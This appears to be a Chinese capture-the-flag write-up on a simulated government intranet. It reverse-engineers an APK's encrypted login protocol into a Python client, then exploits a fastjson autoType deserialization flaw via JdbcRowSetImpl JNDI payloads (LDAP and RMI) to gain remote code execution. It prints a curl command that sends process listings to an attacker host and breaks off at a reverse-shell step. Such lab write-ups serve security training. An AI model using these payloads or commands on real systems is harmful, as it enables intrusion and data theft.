+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763649522-aa516ed5-cca1-403e-a2c9-7b102dc8d908.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现是一个政务内网资源下载中心，点击下载就可以直接下载，下载后是一个zst.apk</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764237874-438e256c-5cec-447a-b826-b52aea4545e9.png" srcset="/img/loading.gif" lazyload></p>
+<p>再看看另一个端口，发现直接http访问是报错页面，路径没扫到什么，怀疑可能是apk里边在调用</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795765256997-ce1ac11d-ba68-402e-b331-c70e26c401d6.png" srcset="/img/loading.gif" lazyload></p>
+<h3 id="3，apk分析"><a href="#3，apk分析" class="headerlink" title="3，apk分析"></a>3，apk分析</h3><p>我们拆开APK看看服务</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795765362631-7514503f-2c27-41bd-9eb2-1e77db5fcc69.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现在MainActivity里边有sendLoginRequest，发登录请求的类，但是这边显示反编译失败了</p>
+<p>主要原因这边也写了，因为该方法的指令数量多达1095条</p>
+<p>如果我们把代码注释级别修改为DEBUG我们就能直接看见底层的原始字节码了</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">jadx --single-class com.example.Mobile.MainActivity --single-class-output MainActivity_badcode.java --show-bad-code --comments-level debug --no-res zst.apk<br></code></pre></td></tr></table></figure>
+
+<p>我们可以直接用命令</p>
+<p>只反编译这一个类，然后把反编译之后的结果保存到一个java文件</p>
+<p>核心参数是这两条</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">--show-bad-code --comments-level debug <br></code></pre></td></tr></table></figure>
+
+<p>即显示错误代码，把注释级别设置为debug级别</p>
+<p>所以利用这条命令，我们即可看见这一部分</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796177452538-ac180d24-6dc0-4c9e-bcad-cb6862cedb5f.png" srcset="/img/loading.gif" lazyload></p>
+<p>接下来就是审计java代码了</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">d2 = &#123;&quot;Lcom/example/Mobile/MainActivity;&quot;, &quot;Landroidx/activity/ComponentActivity;&quot;, &quot;&lt;init&gt;&quot;, &quot;()V&quot;, &quot;onCreate&quot;, &quot;&quot;, &quot;savedInstanceState&quot;, &quot;Landroid/os/Bundle;&quot;, &quot;LoginScreen&quot;, &quot;(Landroidx/compose/runtime/Composer;I)V&quot;, &quot;sendLoginRequest&quot;, &quot;&quot;, &quot;serverUrl&quot;, HintConstants.AUTOFILL_HINT_USERNAME, HintConstants.AUTOFILL_HINT_PASSWORD, &quot;app_debug&quot;, &quot;message&quot;&#125;<br></code></pre></td></tr></table></figure>
+
+<p>主要带着五个问题去看</p>
+<p>往哪发，发什么，怎么保护，密钥从哪来，回来什么格式</p>
+<p>首先看往哪发</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796178129090-ece42f34-9357-4542-9439-9277659c009b.png" srcset="/img/loading.gif" lazyload></p>
+<p>直接对url定位并查看上下文即可发现，<a target="_blank" rel="noopener" href="http://172.16.22.88:8080/api/login">http://172.16.22.88:8080/api/login</a></p>
+<p>符合我们之前的猜想，这个ip的8080端口就是在apk内部进行调用</p>
+<p>之后看发什么</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796178376570-2f2cda61-1fdc-4669-84be-d67c858896e1.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以看到这边是POST请求发的原始字节流</p>
+<p>之后看怎么保护的</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796178438362-cb4f7fda-b4a1-47cb-af19-69fe4eed5fe9.png" srcset="/img/loading.gif" lazyload></p>
+<p>这边写的也很清楚</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796180316189-6441da30-6843-43cf-b38e-7a4d63b08803.png" srcset="/img/loading.gif" lazyload></p>
+<p>每次我们请求都会生成新的AES密钥，长度128位，也就是16字节，且仅用于本次登录的JSON加密</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796180377076-5841b1ee-59c1-4c01-ab15-6ccef49737e4.png" srcset="/img/loading.gif" lazyload></p>
+<p>然后在这边可以看到会把username、password和LoginData先序列化成json文本</p>
+<p>然后用AES-128-GCM加密，注意GCM的特点就是解密时候需要正确的IV和tag</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796180546836-e7b6d1ed-2ca2-4e8b-9206-b1c2f0e8d566.png" srcset="/img/loading.gif" lazyload></p>
+<p>最后落到body的是Base64(IV||AES-GCM( 登录JSON)) 的UTF-8文本</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796180575564-901095b8-928b-4548-bb36-3064963d104f.png" srcset="/img/loading.gif" lazyload></p>
+<p>而密钥会以Base64(RSA_PKCS1(AES密钥))的形式放到请求头的X-Encrypted-Key</p>
+<h3 id="4，照着写个客户端"><a href="#4，照着写个客户端" class="headerlink" title="4，照着写个客户端"></a>4，照着写个客户端</h3><p>所以我们知道了发请求的步骤，我们可以直接照着写一个客户端</p>
+<p>公钥我们直接从APK里边抠出来，写死在脚本里边就好了</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br></pre></td><td class="code"><pre><code class="hljs plain">import argparse<br>import base64<br>import json<br>import os<br>import sys<br><br>import requests<br>from cryptography.hazmat.primitives import hashes, serialization<br>from cryptography.hazmat.primitives.asymmetric import padding<br>from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes<br><br>DEFAULT_PUBKEY = (<br>    &quot;MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEAnKum2FOeaPQumhLBpRauv+OMB6pkdqACjbZYkzzP8CZgjwEwmKauXL&quot;<br>    &quot;xzur1beldNDlVnUs83CnnvanPIYW3oP56t0SoqDmWviBTBJ2aCjtrztFYjBixZEYJ2Exp9f6cdFuSMiucPyuhwY8AuFWnGPJ3Mwt8L&quot;<br>    &quot;8ouV9Lc6Ptp67fCZ0aHr1BVu+pXvHVktbcmeCt+61dnyd9iXTDZfIQ9rwrDsTlkEYORN0hckpFWvgaoNXhXm60ioLkk/qtPZSjir&quot;<br>    &quot;0bpDL0w0iZ3+wRJLtUOe3KyGx+C00S5w2cM0Zw1XlmRQ08yj1nObVkaVsfEU8sSk/XFVnuCrO9YfQCa1uxm5ZQIDAQAB&quot;<br>)<br><br>def encrypt(plaintext: bytes, pub_b64: str = DEFAULT_PUBKEY):<br>    aes_key = os.urandom(16)                     # KeyGenerator.getInstance(&quot;AES&quot;).init(128)<br>    iv = os.urandom(12)                          # GCM 标准 IV 长度, 与 Android 上 Cipher.getIV() 一致<br>    enc = Cipher(algorithms.AES(aes_key), modes.GCM(iv)).encryptor()<br>    ciphertext = enc.update(plaintext) + enc.finalize()<br>    body = base64.b64encode(iv + ciphertext + enc.tag)     # ArraysKt.plus(iv, encryptedData), doFinal 的输出自带 tag<br>    pub = serialization.load_der_public_key(base64.b64decode(pub_b64))<br>    enc_key = base64.b64encode(pub.encrypt(aes_key, padding.PKCS1v15()))<br>    return body, enc_key<br><br>def build(plaintext: str, pub_b64: str = DEFAULT_PUBKEY):<br>    body, enc_key = encrypt(plaintext.encode(&quot;utf-8&quot;), pub_b64)<br>    return &#123;&quot;data&quot;: body, &quot;headers&quot;: &#123;&quot;Content-Type&quot;: &quot;application/octet-stream&quot;, &quot;X-Encrypted-Key&quot;: enc_key&#125;&#125;<br><br>def send(url, plaintext, proxy=None, pub_b64=DEFAULT_PUBKEY, timeout=20):<br>    req = build(plaintext, pub_b64)<br>    proxies = &#123;&quot;http&quot;: proxy, &quot;https&quot;: proxy&#125; if proxy else None<br>    return requests.post(url, data=req[&quot;data&quot;], headers=req[&quot;headers&quot;], proxies=proxies, timeout=timeout)<br><br>def main():<br>    ap = argparse.ArgumentParser(description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)<br>    ap.add_argument(&quot;--url&quot;, default=&quot;http://172.16.22.88:8080/api/login&quot;)<br>    ap.add_argument(&quot;--json&quot;, dest=&quot;plain&quot;, default=&#x27;&#123;&quot;username&quot;:&quot;admin&quot;,&quot;password&quot;:&quot;admin&quot;&#125;&#x27;,<br>                    help=&quot;要加密发送的 JSON 明文&quot;)<br>    ap.add_argument(&quot;--json-file&quot;, default=None, help=&quot;从文件读明文 JSON（推荐：命令行里不会丢引号）&quot;)<br>    ap.add_argument(&quot;--json-b64&quot;, default=None, help=&quot;明文的 base64（同样是为了绕开 shell 引号）&quot;)<br>    ap.add_argument(&quot;--dry-run&quot;, action=&quot;store_true&quot;, help=&quot;只打印将要加密的明文，不发请求&quot;)<br>    ap.add_argument(&quot;--proxy&quot;, default=None, help=&quot; socks5h://127.0.0.1:1080 &quot;)<br>    ap.add_argument(&quot;--pubkey-b64&quot;, default=DEFAULT_PUBKEY)<br>    a = ap.parse_args()<br>    if a.json_b64:<br>        a.plain = base64.b64decode(a.json_b64).decode(&quot;utf-8&quot;)<br>    elif a.json_file:<br>        with open(a.json_file, &quot;r&quot;, encoding=&quot;utf-8&quot;) as f:<br>            a.plain = f.read().strip()<br>    if a.dry_run:<br>        print(&quot;[*] 明文:&quot;, a.plain)<br>        print(&quot;[*] 字节数:&quot;, len(a.plain.encode(&quot;utf-8&quot;)))<br>        return<br>    if a.save_pem:<br>        der = base64.b64decode(a.pubkey_b64)<br>        pem = serialization.load_der_public_key(der).public_bytes(<br>            serialization.Encoding.PEM, serialization.PublicFormat.SubjectPublicKeyInfo)<br>        open(a.save_pem, &quot;wb&quot;).write(pem)<br>        print(&quot;[+] 公钥已存到&quot;, a.save_pem)<br>    print(&quot;[*] 明文:&quot;, a.plain)<br>    try:<br>        r = send(a.url, a.plain, a.proxy, a.pubkey_b64)<br>    except requests.exceptions.RequestException as e:<br>        print(&quot;[!] 请求失败:&quot;, e)<br>        sys.exit(1)<br>    print(f&quot;[*] HTTP &#123;r.status_code&#125;  (&#123;len(r.content)&#125; 字节)&quot;)<br>    print(r.text)<br><br>if __name__ == &quot;__main__&quot;:<br>    main()<br></code></pre></td></tr></table></figure>
+
+<p>于是我们可以直接对着<a href="http://172.16.22.88:8080发请求了">http://172.16.22.88:8080发请求了</a></p>
+<p>当然也有别的做法，比如用frida hook住sendLoginRequest，直接调App自己的加密函数，或者改smali重新打包</p>
+<p>但这两种都得把APK真装起来，还得过Detector那一关</p>
+<p>把算法抄出来最省事，而且–json后面换成任何内容都能发（注意一下这边直接贴可能被终端吃掉引号，放在file里边发最妥当</p>
+<p>我们可以先试试看</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">python enc_client.py --proxy socks5h://127.0.0.1:1080 --json-file login.json<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796195543127-0af31be1-7c69-4fb2-be0c-73382a3ed23c.png" srcset="/img/loading.gif" lazyload></p>
+<p>服务端回的是用户名或密码错误，说明它确实把请求解开了，走到了查用户那一步，协议复现没问题</p>
+<h3 id="5，确认fastjson"><a href="#5，确认fastjson" class="headerlink" title="5，确认fastjson"></a>5，确认fastjson</h3><!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796196041502-00455ee1-a742-498c-8bd6-a952ba466a88.png" srcset="/img/loading.gif" lazyload></p>
+<p>我们发现APK里客户端就在用fastjson，推测服务端解析很有可能也有利用fastjson解析json，但仅仅是推测，我们需要证实</p>
+<p>于是我们想到fastjson的几个反序列化漏洞，看看有没有</p>
+<p>而fastjson 的标志性风险点之一是autoType：当 JSON 中包含@type字段时，解析器可能根据该类名实例化对象。若服务端使用受影响版本且未开启 safeMode&#x2F;未限制autoType，则可能触发危险类的Setter调用链。</p>
+<p>因此本次验证假设若服务端使用fastjson且@type被处理</p>
+<p>则提交特定@type的payload后，服务端可能实例化com.sun.rowset.JdbcRowSetImpl，并通过setDataSourceName与setAutoCommit触发 JNDI lookup，根据ldap:&#x2F;&#x2F;协议向测试机发起ldap请求</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs plain">&#123;<br>  &quot;@type&quot;: &quot;com.sun.rowset.JdbcRowSetImpl&quot;,<br>  &quot;dataSourceName&quot;: &quot;ldap://172.16.22.12:1389/a&quot;,<br>  &quot;autoCommit&quot;: true<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>可以看到我们构造的这个payload</p>
+<p>在发送前我们在宿主机nc 1389端口，于是反序列化后会按照LDAP协议发送一个BindRequest，被我们nc读到</p>
+<p>但是nc只是一个简陋的TCP监听器，不会有响应，所以我们的请求报错是正常的</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796199989320-c57b5db9-2cc9-433e-bb16-6770e795225b.png" srcset="/img/loading.gif" lazyload></p>
+<p>而nc收到的内容，我们可以直接落盘然后xxd读</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs plain">nc -lvnp 1389 &gt; /tmp/cap.bin<br>xxd /tmp/cap.bin<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796200136632-ec27c7f4-0b4a-4ca2-87af-c3760821ef5e.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以发现nc是读到了东西的</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs plain">30 0c                LDAPMessage (SEQUENCE)，长度 12<br>02 01 01             messageID = 1<br>60 07                BindRequest（application tag 0），长度 7<br>02 01 03             version = 3<br>04 00                name = &quot;&quot;，空<br>80 00                simple 认证，密码空<br></code></pre></td></tr></table></figure>
+
+<p>0400和8000说明是匿名bind</p>
+<p>这边坐实了我们刚刚的假设，我们nc接收到了连接，所以说明我们的@type是成功被解析的</p>
+<p>而且之前的一系列假设都能证实，包括autoType开着，JdbcRowSetImpl实例化，等等</p>
+<p>也确认了存在fastjson反序列化漏洞</p>
+<h3 id="6，利用反序列化漏洞RCE"><a href="#6，利用反序列化漏洞RCE" class="headerlink" title="6，利用反序列化漏洞RCE"></a>6，利用反序列化漏洞RCE</h3><p>接下来就是JNDI注入的标准套路：让目标来lookup一个我们控制的地址，回给它一个恶意的对象，在它那边触发代码执行</p>
+<!-- 这是一个链接，标题为：https://github.com/vulhub/java-chains -->
+<p><a target="_blank" rel="noopener" href="https://github.com/vulhub/java-chains">https://github.com/vulhub/java-chains</a></p>
+<p>我们这边为了方便可以直接用java-chains来做，直接下载之后放到宿主机比较好，毕竟工具起了服务之后要接收内网那个地址回连的</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201218040-dd0d0353-39eb-45ef-ab99-cdfc0bc88c95.png" srcset="/img/loading.gif" lazyload></p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201297774-56d73b0b-6757-40d4-96f0-743d86fdb8b8.png" srcset="/img/loading.gif" lazyload></p>
+<p>直接.&#x2F;start.sh即可启动了，我们还可以动态转发到本机，看看ui页面</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">ssh -L 8011:127.0.0.1:8011 root@8.130.159.121<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201541609-97cabdbc-e026-4cac-8fb7-0c3a1f2ce8b7.png" srcset="/img/loading.gif" lazyload></p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201575723-c8aa90bd-c7d1-4f5b-bb4a-07d79881490a.png" srcset="/img/loading.gif" lazyload></p>
+<p>启服务的时候会给密码</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201629265-c1385e66-cc1c-4b9b-a0df-fb7ec671ca37.png" srcset="/img/loading.gif" lazyload></p>
+<p>进入页面，我们这边就可以利用这个平台</p>
+<p>注意这边我们最后使用的是RMI，因为LDAP把Java对象放在查询结果的javaSerializedData里</p>
+<p>而这边JDK默认拒绝反序列化LDAP返回的javaSerializedData</p>
+<p>但是RMI注册表的lookup返回值必须反序列化才能用，且不走那组检查，所以我们这边选择RMI来打</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201935291-bfc401f5-b09d-40ad-8939-301ad338e6e9.png" srcset="/img/loading.gif" lazyload></p>
+<p>直接选择RMI绕高版本JDK反序列化来构造payload，这边可以自定义路径，无所谓，选对链子就好</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796211128342-fcad2170-1f2e-4115-a532-d02eec822d3f.png" srcset="/img/loading.gif" lazyload></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs plain">&#123;<br>    &quot;@type&quot;: &quot;com.sun.rowset.JdbcRowSetImpl&quot;,<br>    &quot;dataSourceName&quot;: &quot;rmi://172.16.22.12:50388/ok&quot;,<br>    &quot;autoCommit&quot;: true<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796211151696-8678d77e-98a6-407f-a8cf-28146976726d.png" srcset="/img/loading.gif" lazyload></p>
+<p>执行的命令也可以在下边看见</p>
+<p>由于这边Exec组件做的事情只有bash -c 我们的命令</p>
+<p>stdout没有接回任何地方，所以我们看不见回显</p>
+<p>我们找个可以看见回显的命令，比如先在宿主机nc，然后curl一下宿主机的1389端口，发现命令被成功执行</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796211165819-d1f68f79-1026-4b7f-89e6-f15f1d255263.png" srcset="/img/loading.gif" lazyload></p>
+<p>所以我们其实也可以直接把内容收集起来发到我们监听的端口</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">&#123; id; ps aux; &#125; | curl -s -d @- http://172.16.22.12:1389/recon<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796211647099-71195da8-fe89-413f-97df-2000946129e1.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以看到我们已经成功打反序列化RCE了</p>
+<h3 id="7，反弹shell"><a href="#7，反弹shell" class="headerlink" title="7，反弹shell"></a>7，反弹shell</h3><p>我们RCE之后当然要继续拿shell，手段有很多，像之前一样传内存马当然也可以，也比较好，像第一台机子后边要持续利用的持久化比较重要<br>这边多展示一些以后也好找倒是，这边就直接反弹shell好了，继续监听1389端口</p>
+<!-- 这是一张图片，ocr 内容为： -->
